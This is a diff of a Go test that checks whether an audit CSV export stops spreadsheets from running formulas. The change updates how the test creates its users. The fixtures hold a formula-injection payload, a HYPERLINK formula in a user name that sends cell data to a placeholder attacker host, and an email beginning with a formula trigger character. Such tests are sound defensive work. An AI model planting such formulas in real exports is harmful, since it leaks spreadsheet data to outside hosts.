@@ -286,9 +286,10 @@ func readCSV(t *testing.T, rec *httptest.ResponseRecorder) [][]string {
 func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
 	client := newTestClient(t)
 	token := client.login(t)
-	attacker, err := client.store.CreateUser(t.Context(), testAdminID, control.User{
-		Email: "attacker@example.test", Name: `=HYPERLINK("http://evil.example/?"&A1,"x")`, Roles: []control.Role{control.RoleViewer},
-	}, testUserPassword)
+	attacker, err := client.store.CreateUser(t.Context(), client.adminActor(t), control.NewUser{
+		Email: "attacker@example.test", Name: `=HYPERLINK("http://evil.example/?"&A1,"x")`, Password: testUserPassword,
+		Roles: []control.Role{control.RoleViewer}, Access: control.UserAccess{Mode: control.AccessAll},
+	})
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -296,9 +297,10 @@ func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
 		recordAudit(t, client.store, attacker.ID, "formula.test", resource)
 	}
 	// An address can start with a marker too.
-	mailer, err := client.store.CreateUser(t.Context(), testAdminID, control.User{
-		Email: "+1-evil@example.test", Name: "Mailer", Roles: []control.Role{control.RoleViewer},
-	}, testUserPassword)
+	mailer, err := client.store.CreateUser(t.Context(), client.adminActor(t), control.NewUser{
+		Email: "+1-evil@example.test", Name: "Mailer", Password: testUserPassword,
+		Roles: []control.Role{control.RoleViewer}, Access: control.UserAccess{Mode: control.AccessAll},
+	})
 	if err != nil {
 		t.Fatal(err)
 	}
